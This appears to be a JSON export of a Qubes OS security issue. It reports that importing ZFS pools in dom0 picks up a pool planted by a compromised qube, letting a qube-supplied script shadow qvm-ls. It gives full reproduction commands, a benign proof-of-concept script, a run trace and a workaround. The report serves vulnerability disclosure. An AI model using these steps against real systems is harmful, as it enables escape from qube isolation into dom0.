@@ -1,0 +1,36 @@
+{
+ "__typename": "Issue",
+ "number": 11424,
+ "title": "`zpool import -a` in dom0 imports a ZFS pool from a qube's volume [sec:mid]",
+ "body": "### Qubes OS release\n\nQubes OS 4.3.2, with zfs 2.4.4-1 and 2.4.5-1 in dom0.\n\n### Brief summary\n\nA compromised qube can write a ZFS pool to its own private volume. When the user runs `zpool import -a` in dom0, dom0 imports that pool and mounts its datasets where the pool says. This requires ZFS in dom0, which is opt-in. I reproduced this with zfs 2.4.4-1: a dataset mounted over `/usr/local/bin` made the dom0 user's next `qvm-ls` run a script from a halted qube on the default LVM pool.\n\n### Steps to reproduce\n\n1. Install ZFS in dom0 with `sudo qubes-dom0-update zfs zfs-dkms`, then run `sudo modprobe zfs`.\n2. Create a qube: `qvm-create --label red --prop netvm='' test-vm`\n3. To stand in for a pool that the qube builds itself, build a small pool in dom0 with a dataset that mounts at `/usr/local/bin`:\n   ```\n   truncate -s 128M /tmp/pool.img\n   loop=$(sudo losetup -f --show /tmp/pool.img)\n   sudo zpool create -o cachefile=none -R /mnt/build evil $loop\n   sudo zfs create -o mountpoint=/usr/local/bin evil/bin\n   printf '#!/bin/sh\\necho \"this qvm-ls comes from test-vm\" >&2\\nexec /usr/bin/qvm-ls \"$@\"\\n' | sudo tee /mnt/build/usr/local/bin/qvm-ls >/dev/null\n   sudo chmod 755 /mnt/build/usr/local/bin/qvm-ls\n   sudo zpool export evil\n   sudo losetup -d $loop\n   ```\n4. Write the image to the qube's private volume from inside the qube, delete the copy in dom0, and shut the qube down:\n   ```\n   qvm-run -p -u root test-vm 'cat > /dev/xvdb' < /tmp/pool.img\n   rm /tmp/pool.img\n   qvm-shutdown --wait test-vm\n   ```\n5. Run `sudo zpool import`, then `sudo zpool import -a`.\n6. In a new dom0 terminal, run `findmnt /usr/local/bin` and `qvm-ls --raw-list | head -1`.\n7. Clean up with `sudo zpool export evil` and `qvm-remove -f test-vm`.\n\n### Expected behavior\n\n`zpool import` skips qube volumes, as LVM in dom0 does since [QSB-078](https://github.com/QubesOS/qubes-secpack/blob/main/QSBs/qsb-078-2022.txt).\n\n### Actual behavior\n\ndom0 lists and imports the pool from the qube's volume and mounts a dataset over `/usr/local/bin`, so `qvm-ls` in dom0 runs the script from that dataset.\n\n### Additional information\n\nEven `zpool import` without `-a` makes the dom0 kernel load the qube's pool configuration.\n\nOn the tested system, a reboot imported only the dom0 pool from the cache file.\n\nAs a workaround, search only persistent device links with `sudo zpool import -d /dev/disk/by-id`. Qubes OS creates no such links for qube volumes. With the test qubes halted, this search listed the user's pools on a disk, a LUKS mapping and an LV, and none of the pools the qubes wrote. This search misses pools on zvols because they have no such links.\n\nLogs at https://github.com/faycalbaklouti/qubes-os-security-lab/blob/1fc925cddb5e6a2b462f1b23d46545bcf414b816/proofs/QubesOS__qubes-zfs__zpool-import-qube-volumes/README.md also cover zfs 2.4.5-1, qubes on a ZFS storage pool and running qubes.\n\n<details><summary>Trace of steps 4 to 6 (Qubes OS 4.3.2, zfs 2.4.4-1)</summary>\n\nThe script ran `zpool status` too. `set -x` prefixes commands with `+`.\n\n```\n+ qvm-run -p -u root test-vm 'cat > /dev/xvdb'\n+ rm /tmp/pool.img\n+ qvm-shutdown --wait test-vm\n+ sudo zpool import\n  pool: evil\n    id: 7590912662264909213\n state: ONLINE\naction: The pool can be imported using its name or numeric identifier.\nconfig:\n\n\tevil                                ONLINE\n\t  qubes_dom0-vm--test--vm--private  ONLINE\n+ sudo zpool import -a\n+ sudo zpool status evil\n+ grep -A1 -E '^\\s+evil '\n\tevil                                ONLINE       0     0     0\n\t  qubes_dom0-vm--test--vm--private  ONLINE       0     0     0\n+ findmnt /usr/local/bin\nTARGET         SOURCE   FSTYPE OPTIONS\n/usr/local/bin evil/bin zfs    rw,relatime,xattr,noacl,casesensitive\n+ qvm-ls --raw-list\n+ head -1\nthis qvm-ls comes from test-vm\nanon-whonix\n```\n\n</details>\n\nWritten with AI assistance: AI models found and reproduced the problem and wrote this text, and nothing was checked by hand.\n",
+ "state": "OPEN",
+ "createdAt": "2026-12-17T22:20:41Z",
+ "updatedAt": "2026-12-17T22:20:41Z",
+ "url": "https://github.com/QubesOS/qubes-issues/issues/11424",
+ "author": {
+  "login": "faycalbaklouti"
+ },
+ "labels": {
+  "nodes": [
+   {
+    "name": "P: default"
+   },
+   {
+    "name": "needs diagnosis"
+   }
+  ]
+ },
+ "comments": {
+  "nodes": []
+ },
+ "timelineItems": {
+  "nodes": [
+   {
+    "source": {
+     "url": "https://github.com/QubesOS/qubes-zfs/pull/5",
+     "state": "OPEN"
+    }
+   }
+  ]
+ }
+}
